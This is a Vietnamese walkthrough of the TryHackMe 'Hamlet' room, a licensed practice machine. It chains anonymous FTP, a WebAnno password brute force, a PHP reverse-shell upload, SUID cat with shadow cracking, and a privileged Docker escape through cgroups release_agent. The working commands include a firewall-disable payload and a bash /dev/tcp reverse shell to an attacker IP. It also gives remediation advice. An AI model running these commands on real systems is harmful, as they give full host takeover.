@@ -1,0 +1,166 @@
+---
+title: 'Hamlet'
+description: 'Box chủ đề Shakespeare: upload file tùy đuôi của WebAnno bị một Apache anh em execute để RCE, SUID cat crack root trong container, và một Docker container privileged bị thoát qua cgroups release_agent để lên host root.'
+date: 2026-04-01
+platform: tryhackme
+room: 'Hamlet'
+roomUrl: 'https://tryhackme.com/room/hamlet'
+difficulty: medium
+tags:
+  - 'web'
+  - 'file-upload'
+  - 'rce'
+  - 'password-cracking'
+  - 'docker'
+  - 'container-escape'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'unrestricted file upload'
+  - 'password reuse'
+  - 'weak credentials'
+  - 'privileged container escape'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Hamlet — Kịch trong kịch, từ WebAnno upload đến thoát container**
+
+_Một walkthrough cho phòng "Hamlet" của TryHackMe: anonymous FTP làm lộ một password policy giúp brute login WebAnno, các lần reset mật khẩu trong app và một ghi chú bị lộ pivot ta sang một shell user, upload file tùy đuôi của WebAnno bị một Apache anh em execute để RCE, một SUID_ _`cat`_ _crack root của container, và một Docker container privileged bị thoát qua mẹo cgroups_ _`release_agent`_ _để lấy root trên host._
+
+> Hamlet là máy huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên một mục tiêu luyện tập hợp pháp. Cả sáu flag, mật khẩu thu được và hash root được che — các giá trị `<redacted>` hoặc `THM{<redacted>}` là thật trên máy nhưng được giữ kín ở đây.
+
+---
+
+### **TL;DR — toàn bộ chuỗi**
+
+<Callout type="tldr">
+
+Anonymous **FTP** làm lộ một **password policy** của WebAnno (lowercase, 12–14 ký tự) → dựng một wordlist bằng `cewl` từ `hamlet.txt` của site và brute WebAnno cho **ghost** → quyền cao của ghost cho phép reset user và đọc một annotation làm lộ mật khẩu của **ophelia** → mật khẩu đó được dùng lại cho **FTP** (user flag) → WebAnno cho upload một document với **bất kỳ đuôi nào**, và một Apache anh em trên cổng 8000 lại **execute** nó từ một đường dẫn dễ đoán → thả một PHP reverse shell để RCE dưới `www-data` trong một **Docker container** → một **SUID** **`cat`** đọc `/etc/shadow`; crack hash root và `su` (container root) → container là **privileged**, nên thoát qua mẹo cgroups **`release_agent`** → **root trên host**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+Một bề mặt tấn công đông đúc:
+
+```text
+21/tcp    vsftpd 3.0.3           (anonymous login allowed)
+22/tcp    OpenSSH 7.6p1
+80/tcp    lighttpd 1.4.45        (Hamlet Annotation Project)
+501/tcp   Hamlet quote service   (a gravedigger riddle -> flag 2; no exploit here)
+8000/tcp  Apache 2.4.48          (serves the WebAnno repository)
+8080/tcp  Apache Tomcat          (WebAnno - Log in)
+```
+
+Anonymous FTP trao ra `password-policy.md` (mật khẩu WebAnno là lowercase, 12–14 ký tự) và `ufw.status`; `robots.txt` ở cổng 80 chứa flag 1 và site phục vụ `hamlet.txt`.
+
+### **Điểm yếu: một tính năng an toàn sau một server không an toàn**
+
+Foothold của Hamlet không phải lỗi trong WebAnno — mà là hệ thống dựng quanh nó.
+
+<Callout type="insight">
+
+WebAnno cố ý cho bạn upload một "document" với **bất kỳ đuôi nào** — vô hại tự thân, vì WebAnno không bao giờ execute file annotation. Lỗi nằm ở kiến trúc: **một Apache thứ hai trên cổng 8000 phục vụ cùng thư mục repository đó** và sẽ execute một file `.php`. Upload-như-annotation cộng execute-qua-service-anh-em là RCE, và đường dẫn lưu trữ dễ đoán: `/repository/project/&lt;project_id&gt;/document/&lt;document_id&gt;/source/&lt;filename&gt;`.
+
+</Callout>
+
+### **Bước 1 — brute WebAnno cho ghost bằng wordlist Hamlet**
+
+Policy nói 12–14 ký tự lowercase. Gặt các từ ứng viên thẳng từ vở kịch và brute login WebAnno:
+
+```text
+cewl -m 12 -w wordlist.txt --lowercase http://$IP/hamlet.txt
+# then brute http://$IP:8080 WebAnno login for user 'ghost'
+# -> ghost / <redacted>
+```
+
+### **Bước 2 — pivot trong WebAnno, spray mật khẩu bị lộ sang FTP**
+
+Ghost có quyền WebAnno cao, nên ta có thể reset các user khác (ophelia, admin) và đọc annotation của họ. Một trong các đoạn ophelia chú thích làm lộ một mật khẩu. Nó không dùng được cho WebAnno — nhưng được dùng lại cho tài khoản hệ thống của cô qua FTP (SSH chỉ dùng key):
+
+```text
+ftp $IP            # ophelia / <redacted>  (password spray)
+ftp> get flag      # THM{<redacted>}   (user flag)
+```
+
+### **Bước 3 — WebAnno upload → RCE dưới www-data (trong container)**
+
+Với một user WebAnno mức admin, upload một PHP reverse shell làm document của project, rồi lấy nó qua Apache cổng 8000:
+
+```text
+# upload revshell.php as a document in project 0, then:
+curl "http://$IP:8000/repository/project/0/document/1/source/revshell.php"
+# nc -lvnp 4444  ->  uid=33(www-data)  hostname: 66505608bd11  (a Docker container)
+```
+
+### **Bước 4 — root trong container qua SUID cat**
+
+Trong container không có `sudo`, nhưng danh sách SUID lộ tẩy — `/bin/cat` là setuid root. Đó là một primitive đọc kiểu GTFOBins: dump `/etc/shadow`, crack hash root, và chuyển user:
+
+```text
+find / -perm -4000 2>/dev/null     # ... /bin/cat
+cat /etc/shadow                    # root:$y$...  (yescrypt hash, redacted)
+john --wordlist=rockyou.txt root_hash   # -> cracked (value redacted)
+su root                            # container root
+# /root/.flag and /root/stage/flag  ->  THM{<redacted>}  (flags 5 and 4)
+```
+
+### **Bước 5 — thoát container privileged ra host root**
+
+Container đang chạy privileged — các block device của host nhìn thấy được, và mount thiết bị LVM xác nhận ta với tới được filesystem của host:
+
+```text
+mount /dev/dm-0 /mnt/host && ls /mnt/host   # the real host root fs
+```
+
+Thay vì thả một SSH key, dùng mẹo thoát container kinh điển cgroups `release_agent` để chạy một lệnh trên **host** với quyền root. ufw đang chạy trên host, nên payload đầu tiên tắt nó; payload thứ hai trả về một shell:
+
+```text
+mkdir /tmp/cgrp && mount -t cgroup -o rdma cgroup /tmp/cgrp && mkdir /tmp/cgrp/x
+echo 1 > /tmp/cgrp/x/notify_on_release
+host_path=`sed -n 's/.*\perdir=\([^,]*\).*/\1/p' /etc/mtab`
+echo "$host_path/cmd" > /tmp/cgrp/release_agent
+
+printf '#!/bin/bash\nufw --force disable\n' > /cmd && chmod +x /cmd
+sh -c "echo \$\$ > /tmp/cgrp/x/cgroup.procs"      # fires /cmd as root on the host
+
+printf '#!/bin/bash\nbash -i >& /dev/tcp/%s/1603 0>&1\n' "$ATTACKER_IP" > /cmd && chmod +x /cmd
+sh -c "echo \$\$ > /tmp/cgrp/x/cgroup.procs"      # host reverse shell
+# nc -lvnp 1603  ->  root@hamlet  ->  /root/flag  THM{<redacted>}  (flag 6)
+```
+
+Vì Docker chạy bằng root trên host, host root không cần leo thang thêm.
+
+### **Mức độ ảnh hưởng**
+
+<Callout type="critical">
+
+**Nghiêm trọng — web RCE có xác thực dẫn tới host root.** Upload-cộng-Apache-anh-em cho thực thi mã từ xa (\~**CVSS 3.1 8.8**, `AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H`), và **container privileged** biến RCE trong container thành chiếm toàn bộ host mà không cần một kernel exploit nào — chỉ cần host disk mount được và cgroups `release_agent`. Một mật khẩu root container yếu, crack được, và một mật khẩu FTP dùng lại làm mượt con đường.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Không bao giờ phục vụ repository của WebAnno bằng một web server có PHP.** Upload chỉ nguy hiểm vì một Apache anh em execute nó — hãy phục vụ file annotation như nội dung tĩnh, không thực thi được, hoặc không phục vụ gì cả.
+2. **Đừng chạy container** **`--privileged`\*\***.\*\* Nó phơi bày host device và cho phép cgroups escape; drop capability, dùng user namespace, và giữ host disk ngoài container.
+3. **Gỡ bit SUID khỏi** **`cat`** (và audit mọi binary SUID); đặt mật khẩu root mạnh — các từ kiểu "murder" gục trước rockyou ngay.
+4. **Tắt anonymous FTP** và ngừng dùng lại một mật khẩu cho WebAnno, FTP và tài khoản OS.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Hiểu hệ thống trước service.** Bản thân WebAnno không dính lỗi; cú kết liễu là tương tác của nó với một web server thứ hai. Map cả box trước.
+- **Upload tùy đuôi chỉ an toàn nếu không gì execute nó.** Tìm xem ai phục vụ thư mục upload.
+- **Một công cụ đọc SUID là một rò rỉ credential.** `cat`, `head`, `less` với bit setuid đều đọc được `/etc/shadow`.
+- **Container privileged không phải ranh giới.** Host device mount được và `release_agent` là host root mà không cần một CVE nào.
+
+Cảm ơn bạn đã đọc. Hamlet xứng với tên gọi của nó — một vở kịch trong vở kịch, nơi tấn bi kịch thật là một container lồng trong một host, và màn cuối là một mẹo cgroups bước thẳng ra sân khấu.
